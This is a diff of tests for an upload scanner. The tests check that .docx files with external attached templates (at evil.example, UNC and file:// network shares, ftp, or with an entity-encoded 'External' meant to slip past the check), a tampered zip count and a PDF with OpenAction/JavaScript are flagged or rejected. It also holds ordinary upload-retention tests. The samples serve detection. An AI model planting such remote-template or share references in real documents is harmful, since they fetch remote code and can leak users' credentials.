@@ -177,6 +177,47 @@ describe("scanUpload", () => {
         const archive = zipSync({"a.txt": strToU8("hello")})
         expect(await scanUpload("files.zip", archive)).toMatchObject({kind: "other"})
     })
+    const docx = (relationship: string) =>
+        zipSync({
+            "[Content_Types].xml": strToU8(`<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"></Types>`),
+            "word/document.xml": strToU8(`<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body/></w:document>`),
+            "word/_rels/document.xml.rels": strToU8(
+                `<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">${relationship}</Relationships>`
+            )
+        })
+    const template = (target: string, mode: string | null = "External") =>
+        `<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="${target}"${mode === null ? "" : ` TargetMode="${mode}"`}/>`
+    test("a docx with an external attached template is active content", async () => {
+        // The character reference decodes to "External" before the check
+        expect(await scanUpload("a.docx", docx(template("https://evil.example/t.dotm", "Exter&#110;al")))).toEqual({malicious: "active_content"})
+        expect(await scanUpload("a.docx", docx(template("https://evil.example/t.dotm")))).toEqual({malicious: "active_content"})
+        const internal = `<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="document.xml"/>`
+        expect(await scanUpload("a.docx", docx(internal))).toMatchObject({kind: "office"})
+    })
+    test("external templates on network paths are active content, local ones are fine", async () => {
+        for (const target of ["\\\\evil\\share\\t.dotx", "file://evil/share/t.dotx", "file:////evil/share/t.dotx", "ftp://evil.example/t.dotx"]) {
+            expect(await scanUpload("a.docx", docx(template(target)))).toEqual({malicious: "active_content"})
+        }
+        for (const target of ["file:///C:\\Users\\a\\Templates\\t.dotx", "C:\\Users\\a\\Templates\\t.dotx", "file:///Users/a/t.dotx", "file://localhost/Users/a/t.dotx"]) {
+            expect(await scanUpload("a.docx", docx(template(target)))).toMatchObject({kind: "office"})
+        }
+    })
+    test("a zip with a patched entries-on-this-disk count is rejected", async () => {
+        const patch = (b: Uint8Array) => {
+            const out = b.slice()
+            const dv = new DataView(out.buffer, out.byteOffset, out.byteLength)
+            for (let i = out.length - 22; i >= 0; i--) {
+                if (dv.getUint32(i, true) === 0x06054b50) {
+                    dv.setUint16(i + 8, dv.getUint16(i + 10, true) + 1, true)
+                    break
+                }
+            }
+            return out
+        }
+        const good = zipSync({"a.txt": strToU8("hello")})
+        expect(await scanUpload("files.zip", good)).toMatchObject({kind: "other"})
+        expect("rejected" in (await scanUpload("files.zip", patch(good)))).toBe(true)
+    })
     test("a PDF with JavaScript or OpenAction is active content", async () => {
         const pdf = strToU8("%PDF-1.4\n1 0 obj<</OpenAction<</JavaScript(app.alert)>>>>endobj")
         expect(await scanUpload("doc.pdf", pdf)).toEqual({malicious: "active_content"})
@@ -341,8 +382,8 @@ describe("discardDueUploads", () => {
 
     test("ended mode discards uploads of ended sessions only", async () => {
         const uploads = [
-            {_id: "u-ended", sessionId: "s-ended", createdAt: daysAgo(1)},
-            {_id: "u-open", sessionId: "s-open", createdAt: daysAgo(1)}
+            {_id: "u-ended", sessionId: "s-ended", createdAt: daysAgo(1), ready: true},
+            {_id: "u-open", sessionId: "s-open", createdAt: daysAgo(1), ready: true}
         ]
         const sessions = [{_id: "s-ended", endedAt: daysAgo(1)}, {_id: "s-open"}]
         const {db, deleted} = stubDiscard(uploads, sessions, {uploadDiscard: "ended", uploadDiscardDays: 30})
@@ -354,19 +395,42 @@ describe("discardDueUploads", () => {
 
     test("days mode discards by age", async () => {
         const uploads = [
-            {_id: "u-old", sessionId: "s", createdAt: daysAgo(40)},
-            {_id: "u-new", sessionId: "s", createdAt: daysAgo(5)}
+            {_id: "u-old", sessionId: "s", createdAt: daysAgo(40), ready: true},
+            {_id: "u-new", sessionId: "s", createdAt: daysAgo(5), ready: true}
         ]
-        const {deleted} = stubDiscard(uploads, [], {uploadDiscard: "days", uploadDiscardDays: 30})
+        const {deleted} = stubDiscard(uploads, [{_id: "s"}], {uploadDiscard: "days", uploadDiscardDays: 30})
         expect(await discardDueUploads(now)).toBe(1)
         expect(deleted).toEqual(["u-old"])
     })
 
+    test("uploads whose session no longer exists are discarded in never and ended modes", async () => {
+        for (const uploadDiscard of ["never", "ended"]) {
+            const uploads = [
+                {_id: "u-gone", sessionId: "s-gone", createdAt: daysAgo(1), ready: true},
+                {_id: "u-alive", sessionId: "s-alive", createdAt: daysAgo(1), ready: true}
+            ]
+            const {deleted} = stubDiscard(uploads, [{_id: "s-alive"}], {uploadDiscard, uploadDiscardDays: 30})
+            expect(await discardDueUploads(now)).toBe(1)
+            expect(deleted).toEqual(["u-gone"])
+        }
+    })
+
+    test("never-ready uploads are discarded after an hour, recent and ready ones are kept", async () => {
+        const uploads = [
+            {_id: "u-stuck", sessionId: "s", createdAt: new Date(now.getTime() - 2 * 3600 * 1000)},
+            {_id: "u-fresh", sessionId: "s", createdAt: new Date(now.getTime() - 10 * 60 * 1000)},
+            {_id: "u-ready", sessionId: "s", createdAt: new Date(now.getTime() - 2 * 3600 * 1000), ready: true}
+        ]
+        const {deleted} = stubDiscard(uploads, [{_id: "s"}], {uploadDiscard: "never", uploadDiscardDays: 30})
+        expect(await discardDueUploads(now)).toBe(1)
+        expect(deleted).toEqual(["u-stuck"])
+    })
+
     test("orphaned uploads are always discarded, and orphaned+discarded records are deleted", async () => {
         const uploads = [
-            {_id: "u-orphan", sessionId: "gone", createdAt: daysAgo(1), orphanedAt: daysAgo(1)},
-            {_id: "u-orphan-done", sessionId: "gone", createdAt: daysAgo(2), orphanedAt: daysAgo(2), discardedAt: daysAgo(1)},
-            {_id: "u-active", sessionId: "s", createdAt: daysAgo(1)}
+            {_id: "u-orphan", sessionId: "gone", createdAt: daysAgo(1), orphanedAt: daysAgo(1), ready: true},
+            {_id: "u-orphan-done", sessionId: "gone", createdAt: daysAgo(2), orphanedAt: daysAgo(2), discardedAt: daysAgo(1), ready: true},
+            {_id: "u-active", sessionId: "s", createdAt: daysAgo(1), ready: true}
         ]
         const {db, deleted} = stubDiscard(uploads, [{_id: "s"}], {uploadDiscard: "never", uploadDiscardDays: 30})
         expect(await discardDueUploads(now)).toBe(1)
